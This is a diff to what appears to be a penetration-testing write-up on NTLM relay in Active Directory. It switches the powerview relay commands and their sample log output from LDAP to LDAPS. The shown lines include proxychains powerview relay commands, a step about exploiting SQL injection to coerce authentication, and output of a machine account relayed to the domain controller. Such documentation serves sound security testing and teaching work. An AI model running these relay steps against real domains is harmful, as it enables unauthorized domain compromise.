@@ -95,7 +95,7 @@ nt authority\system
 - Run powerview in the attacker machine with defined the `--relay`, `--relay-host` and `--relay-port`.
 
 ```cs
-└─# proxychains4 -q powerview 10.10.10.10 --relay --relay-host 0.0.0.0 --relay-port 80 --use-ldap
+└─# proxychains4 -q powerview 10.10.10.10 --relay --relay-host 0.0.0.0 --relay-port 80 --use-ldaps
 ```
 
 - Exploit the SQL Injection and ensure to include `-UseDefaultCredentials`.
@@ -107,13 +107,13 @@ nt authority\system
 - The result, you successfully authenticate to `DC`
 
 ```cs
-└─# proxychains4 -q powerview 10.10.10.10 --relay --relay-host 0.0.0.0 --relay-port 80 --use-ldap
+└─# proxychains4 -q powerview 10.10.10.10 --relay --relay-host 0.0.0.0 --relay-port 80 --use-ldaps
 [2024-02-03 04:09:02] Setting up HTTP Server on port 80
 [2024-02-03 04:09:19] HTTPD(81): Client requested path: /abc
 [2024-02-03 04:09:19] HTTPD(81): Client requested path: /abc
-[2024-02-03 04:09:19] HTTPD(81): Connection from 127.0.0.1 controlled, attacking target ldap://10.10.10.10
+[2024-02-03 04:09:19] HTTPD(81): Connection from 127.0.0.1 controlled, attacking target ldaps://10.10.10.10
 [2024-02-03 04:09:20] HTTPD(81): Client requested path: /abc
-[2024-02-03 04:09:22] HTTPD(81): Authenticating against ldap://10.10.10.10 as DOMAIN/SQL03$ SUCCEED
+[2024-02-03 04:09:22] HTTPD(81): Authenticating against ldaps://10.10.10.10 as DOMAIN/SQL03$ SUCCEED
 (LDAP)-[10.10.10.10]-[DOMAIN\SQL03$]
 PV >
 ```
